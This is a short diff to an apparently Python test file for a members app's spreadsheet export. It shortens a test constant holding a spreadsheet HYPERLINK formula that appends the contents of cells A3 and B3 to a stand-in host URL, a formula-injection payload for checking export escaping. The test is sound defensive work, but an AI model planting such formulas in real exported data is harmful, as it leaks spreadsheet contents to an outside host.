@@ -23,7 +23,8 @@ from members.models import LJPProposal
 from members.models import Member
 from members.models import MUSKELKRAFT_ANREISE
 
-FORMULA = '=HYPERLINK("https://evil.example/?"&A3&B3,"Details")'
+# At most 50 characters: it goes into Group.name and Freizeit.place, which MySQL enforces.
+FORMULA = '=HYPERLINK("https://e.example/?"&A3&B3,"Details")'
 
 
 def cells(filename):
